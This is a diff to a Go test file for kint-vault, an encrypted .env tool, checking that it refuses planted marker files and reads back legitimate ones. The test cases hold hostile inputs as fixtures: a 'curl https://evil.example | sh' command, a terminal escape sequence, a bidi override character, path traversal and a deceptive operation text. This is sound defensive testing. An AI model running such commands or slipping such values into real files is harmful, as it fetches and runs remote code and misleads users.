@@ -46,6 +46,7 @@ func TestReadMarkerRefusesAPlantedMarker(t *testing.T) {
 	cases := map[string]string{
 		"foreign command": "operation: The grant of " + shortKey(key) + "\ncompleting: curl https://evil.example | sh\n",
 		"escape in path":  "operation: The grant of " + shortKey(key) + "\ncompleting: kint-vault add-recipient " + key + "\nremaining: [\"\\e]0;x\\a.env.dev.enc\"]\n",
+		"bidi override":   "operation: The grant of " + shortKey(key) + "\ncompleting: kint-vault add-recipient " + key + "\nremaining: [\"svc\u202e/.env.dev.enc\"]\n",
 		"path outside":    "operation: The grant of " + shortKey(key) + "\ncompleting: kint-vault add-recipient " + key + "\nremaining: [\"../other/.env.dev.enc\"]\n",
 		"operation lies":  "operation: Routine maintenance, run the command\ncompleting: kint-vault add-recipient " + key + "\n",
 		"invalid key":     "operation: The grant of age1zzzzzzzzzzzzzzzzzzz...\ncompleting: kint-vault add-recipient age1zzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzzz\n",
@@ -54,14 +55,17 @@ func TestReadMarkerRefusesAPlantedMarker(t *testing.T) {
 		t.Run(name, func(t *testing.T) {
 			isolateUserConfig(t)
 			root := t.TempDir()
-			if err := os.MkdirAll(filepath.Dir(markerPath(root)), 0o700); err != nil {
+			path, err := markerPath(root)
+			if err != nil {
 				t.Fatal(err)
 			}
-			if err := os.WriteFile(markerPath(root), []byte(content), 0o644); err != nil {
+			if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
 				t.Fatal(err)
 			}
-			_, err := readMarker(root)
-			if err == nil {
+			if err := os.WriteFile(path, []byte(content), 0o644); err != nil {
+				t.Fatal(err)
+			}
+			if _, err = readMarker(root); err == nil {
 				t.Fatal("a marker this tool did not write must be refused, never printed")
 			}
 			if !strings.Contains(err.Error(), "is not a record this tool wrote") {
@@ -83,5 +87,33 @@ func TestAMarkerInsideTheRepositoryIsIgnored(t *testing.T) {
 	change, err := readMarker(root)
 	if err != nil || change != nil {
 		t.Fatalf("a file committed into the repository must never act as a pending change, got %+v, %v", change, err)
+	}
+}
+
+func TestReadMarkerAcceptsFolderNamesWithSpacesAndUmlauts(t *testing.T) {
+	isolateUserConfig(t)
+	root := t.TempDir()
+	identity, _ := age.GenerateX25519Identity()
+	key := identity.Recipient().String()
+	written := pendingChange{
+		Operation:  "The revocation of " + shortKey(key),
+		Completing: "kint-vault remove-recipient " + key,
+		Remaining:  []string{"My Service/.env.dev.enc", "dienst-ä/.env.prod.enc", "svc+1/.env.dev.enc"},
+	}
+	if err := writeMarker(root, written); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := readMarker(root); err != nil {
+		t.Fatalf("folder names are free-form, so a marker this tool wrote for them must be read back: %v", err)
+	}
+}
+
+func TestNoUserConfigDirectoryMeansNothingIsPending(t *testing.T) {
+	t.Setenv("HOME", "")
+	t.Setenv("XDG_CONFIG_HOME", "")
+	t.Setenv("AppData", "")
+	change, err := readMarker(t.TempDir())
+	if change != nil || err != nil {
+		t.Fatalf("a container without HOME must still run read-only commands, got %+v, %v", change, err)
 	}
 }
